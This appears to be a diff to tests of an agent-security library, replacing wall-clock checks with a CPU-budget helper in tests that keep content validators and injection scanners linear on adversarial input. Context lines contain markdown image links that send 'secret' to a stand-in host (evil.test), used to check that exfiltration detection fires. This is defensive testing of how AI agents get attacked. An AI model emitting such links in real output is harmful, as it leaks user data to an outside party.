@@ -50,6 +50,7 @@ from agentsec.sandbox.subprocess_runner import check_options
 from agentsec.sandbox.validators import check_arg, check_url
 from agentsec.threatmodel import render_markdown, validate_system
 from agentsec.types import AttackInput, ToolCall
+from tests.timing import cpu_budget
 
 # ---------------------------------------------------------------- numeric limits
 
@@ -975,11 +976,10 @@ def test_verify_reports_invalid_utf8_as_tampering(tmp_path):
 )
 def test_new_markup_and_credential_patterns_stay_linear(text):
     """Both used to retry from every '<' / '.', taking minutes on 200k characters."""
-    start = time.perf_counter()
-    DangerousContentValidator().sanitize(text)
-    redact_text(text)
-    # Minutes when quadratic; ~1.2s locally, and shared CI runners are slower.
-    assert time.perf_counter() - start < 5.0
+    with cpu_budget(5.0):
+        DangerousContentValidator().sanitize(text)
+        redact_text(text)
+        # Minutes when quadratic; ~1.2s locally, and shared CI runners are slower.
 
 
 # ---------------------------------------------------------------- review follow-ups
@@ -1131,9 +1131,8 @@ def test_plain_reference_links_still_honour_links_action():
 
 
 def test_image_extraction_stays_linear_on_unclosed_tags():
-    start = time.perf_counter()
-    ExfilLinkValidator().check("<img" * 50_000 + "![a][" * 20_000)
-    assert time.perf_counter() - start < 2.0
+    with cpu_budget(2.0):
+        ExfilLinkValidator().check("<img" * 50_000 + "![a][" * 20_000)
 
 
 def test_a_blocking_sync_approver_does_not_stall_the_event_loop():
@@ -1212,9 +1211,8 @@ def test_fetch_attribute_text_inside_another_attribute_value_is_not_a_fetch():
 
 
 def test_markdown_image_extraction_is_linear_on_unclosed_alt_text():
-    start = time.perf_counter()
-    ExfilLinkValidator().check("![" * 100_000)
-    assert time.perf_counter() - start < 2.0
+    with cpu_budget(2.0):
+        ExfilLinkValidator().check("![" * 100_000)
 
 
 def test_session_tainted_while_the_approver_waits_is_rechecked_before_commit():
@@ -1505,11 +1503,10 @@ def test_long_or_unterminated_quoted_secrets_are_redacted(quote):
 
 def test_repeated_image_openers_do_not_stall_the_scanner():
     scanner = InjectionScanner()
-    start = time.perf_counter()
-    scanner.scan("![" * 50_000)  # was quadratic: over a second here, minutes for a full body
-    OutputGuard.default().process("eyJ-" * 25_000)  # the JWT rule had the same shape
-    # Linear here takes ~0.5-1 s on a loaded CI runner; quadratic takes minutes.
-    assert time.perf_counter() - start < 3.0
+    with cpu_budget(3.0):
+        scanner.scan("![" * 50_000)  # was quadratic: over a second here, minutes for a full body
+        OutputGuard.default().process("eyJ-" * 25_000)  # the JWT rule had the same shape
+        # Linear here takes ~0.5-1 s on a loaded CI runner; quadratic takes minutes.
     long_label = "![" + "a " * 5000 + "](https://evil.test/?d=secret)"
     assert "exfil_markdown" in scanner.scan(long_label).signals
     assert "exfil_markdown" in scanner.scan("![x](https://evil.test/p?d=secret)").signals
@@ -1646,11 +1643,16 @@ def test_ordinary_links_and_plain_images_are_not_exfiltration(markup):
 
 def test_bracket_heavy_text_does_not_stall_the_exfil_signal():
     scanner = InjectionScanner()
-    start = time.perf_counter()
-    for text in ("![" * 50_000, "![ [" * 40_000, "![x]" * 40_000, "[r]: " * 40_000, "\n[" * 80_000):
-        scanner.scan(text)
-    # About 0.6 s locally; a quadratic scan takes minutes. The margin absorbs slow CI runners.
-    assert time.perf_counter() - start < 5.0
+    with cpu_budget(5.0):
+        for text in (
+            "![" * 50_000,
+            "![ [" * 40_000,
+            "![x]" * 40_000,
+            "[r]: " * 40_000,
+            "\n[" * 80_000,
+        ):
+            scanner.scan(text)
+        # About 0.6 s locally; a quadratic scan takes minutes. The margin absorbs slow CI runners.
 
 
 @pytest.mark.parametrize(
@@ -1698,9 +1700,8 @@ def test_parenthesis_heavy_image_urls_do_not_stall_the_exfil_signal():
         "![a](https://" + "\\(" * 100_000,
     )
     for text in texts:
-        start = time.perf_counter()
-        scanner.scan(text)
-        assert time.perf_counter() - start < 1.0, text[:40]
+        with cpu_budget(1.0, text[:40]):
+            scanner.scan(text)
 
 
 @pytest.mark.parametrize(
